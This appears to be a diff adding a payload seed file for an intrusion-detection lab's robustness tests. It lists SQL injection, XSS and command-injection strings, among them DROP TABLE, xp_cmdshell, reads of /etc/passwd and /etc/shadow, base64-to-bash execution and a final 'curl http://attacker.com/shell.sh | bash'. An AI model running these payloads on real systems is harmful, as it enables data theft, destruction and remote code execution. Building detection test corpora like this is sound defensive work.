@@ -1,0 +1,147 @@
+# ==============================================================================
+# Multi-Attack POC Seeds - IDS_lab Robustness Test Suite
+# 覆盖类型:
+#   [SQL]  逻辑型 / UNION注入 / 布尔盲注 / 时间盲注 / 报错注入 /
+#          堆叠查询 / 编码混淆 / 数据库特定语法
+#   [XSS]  标签型 / 事件驱动型 / 协议伪造型 / 编码绕过型
+#   [RCE]  命令拼接型 / 变量替换型 / 通配符型 / 编码执行型
+# ==============================================================================
+
+# ── 1. 经典认证绕过 (Classic Auth Bypass) ─────────────────────────────────────
+1' OR '1'='1; --
+' OR 1=1--
+admin'--
+' OR 'x'='x
+1 OR 1=1#
+') OR ('1'='1
+
+# ── 2. UNION 联合注入 (UNION-based Extraction) ────────────────────────────────
+' UNION SELECT null,username,password FROM users--
+1' UNION SELECT 1,table_name,3 FROM information_schema.tables--
+1 UNION ALL SELECT 1,2,group_concat(schema_name) FROM information_schema.schemata--
+' UNION SELECT NULL,NULL,NULL,NULL--
+
+# ── 3. 布尔盲注 (Boolean-based Blind) ────────────────────────────────────────
+1' AND 1=1--
+1' AND 1=2--
+1' AND SUBSTRING(username,1,1)='a'--
+1 AND (SELECT COUNT(*) FROM users)>0--
+
+# ── 4. 时间盲注 (Time-based Blind) ───────────────────────────────────────────
+1'; WAITFOR DELAY '0:0:5'--
+1' AND SLEEP(5)--
+1' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+1; SELECT pg_sleep(5)--
+
+# ── 5. 报错注入 (Error-based Extraction) ─────────────────────────────────────
+' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT version())))--
+1' AND (SELECT 1 FROM(SELECT COUNT(*),CONCAT((SELECT database()),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)--
+'; EXEC xp_cmdshell('whoami')--
+
+# ── 6. 堆叠查询 (Stacked Queries) ────────────────────────────────────────────
+1'; DROP TABLE users--
+1'; INSERT INTO users(username,password) VALUES('hacker','1234')--
+1'; UPDATE users SET password='pwned' WHERE '1'='1'--
+
+# ── 7. 编码与语法混淆 (Encoding & Obfuscation) ────────────────────────────────
+# 内联注释拆分关键字
+1'/**/OR/**/1=1--
+' UN/**/ION SE/**/LECT 1,2,3--
+# 大小写变形
+1' uNiOn sElEcT nUlL,uSeRnAmE,pAsSwOrD fRoM uSeRs--
+# 十六进制编码表名
+' UNION SELECT 1,2,password FROM 0x7573657273--
+# 空白符替换 (tab/换行代替空格)
+1'%09UNION%09SELECT%09NULL,version(),NULL--
+# URL 双重编码
+%2527%2520UNION%2520SELECT%2520NULL--
+# CHAR() 函数构造字符串
+' UNION SELECT CHAR(117,115,101,114),CHAR(112,97,115,115),3--
+# 科学计数法绕过数值过滤
+SELECT * FROM users WHERE id=1e0 OR 1e0=1e0--
+
+# ── 8. 数据库特定 Payload (DB-specific) ──────────────────────────────────────
+# MySQL: 读取本地文件
+' UNION SELECT LOAD_FILE('/etc/passwd'),2,3--
+# MSSQL: 获取系统信息
+'; SELECT @@version,system_user,db_name()--
+# PostgreSQL: 命令执行
+'; COPY (SELECT '') TO PROGRAM 'id > /tmp/out'--
+# Oracle: 报错提取
+' AND 1=ctxsys.drithsx.sn(1,(SELECT banner FROM v$version WHERE ROWNUM=1))--
+
+# ==============================================================================
+# XSS (Cross-Site Scripting) POC
+# ==============================================================================
+
+# ── 9. 标签型 XSS (Tag-based) ────────────────────────────────────────────────
+<script>alert(1)</script>
+<script>alert(document.cookie)</script>
+<img src=x onerror=alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<body onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<marquee onstart=alert(1)>test</marquee>
+<input type="text" value="" onfocus=alert(1) autofocus>
+
+# ── 10. 事件驱动型 XSS (Event Handler-based) ─────────────────────────────────
+<svg/onload=alert(1)>
+<details open ontoggle=alert(1)>
+<video src=x onerror=alert(1)>
+<math href="javascript:alert(1)">click</math>
+<object data="javascript:alert(1)">
+<div onmouseover="alert(1)">hover me</div>
+<form><button formaction="javascript:alert(1)">click</button></form>
+<a href="#" onclick="eval(atob('YWxlcnQoMSk='))">click</a>
+
+# ── 11. 协议伪造型 XSS (Protocol-based) ──────────────────────────────────────
+<a href="javascript:alert(1)">Click</a>
+<a href="javascript:&#97;lert(1)">Click</a>
+<a href="data:text/html,<script>alert(1)</script>">Click</a>
+<iframe src="javascript:alert(document.domain)">
+
+# ── 12. 编码绕过型 XSS (Encoding Bypass) ─────────────────────────────────────
+<img src=x onerror="\u0061lert(1)">
+<img src=x onerror="&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;">
+<script>eval('ale'+'rt(1)')</script>
+<script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>
+<script>alert`1`</script>
+"><script>alert(1)</script>
+'><img src=x onerror=alert(1)>
+
+# ==============================================================================
+# RCE (Remote Code Execution / Command Injection) POC
+# ==============================================================================
+
+# ── 13. 命令拼接型 (Command Concatenation) ───────────────────────────────────
+; cat /etc/passwd
+| cat /etc/passwd
+&& cat /etc/passwd
+|| cat /etc/passwd
+; ls -la /
+; id; whoami
+; uname -a
+`cat /etc/passwd`
+$(cat /etc/passwd)
+; cat /etc/shadow
+
+# ── 14. 变量替换型 (Variable Substitution) ───────────────────────────────────
+a=c;b=at;$a$b /etc/passwd
+c${IFS}at${IFS}/etc/passwd
+i$()d
+;${IFS}id
+
+# ── 15. 通配符与路径混淆型 (Wildcard & Path Obfuscation) ─────────────────────
+/b?n/c?t /etc/p?sswd
+/bin/c[a]t /etc/passwd
+/???/??t /etc/passwd
+/bin/cat /etc/pass*
+
+# ── 16. 编码执行型 (Encoded Execution) ───────────────────────────────────────
+echo Y2F0IC9ldGMvcGFzc3dk | base64 -d | bash
+echo 'cat /etc/passwd' | sh
+; python3 -c "import os;os.system('id')"
+; perl -e 'system("id")'
+; php -r 'system("id");'
+; ruby -e 'exec("id")'
+; curl http://attacker.com/shell.sh | bash
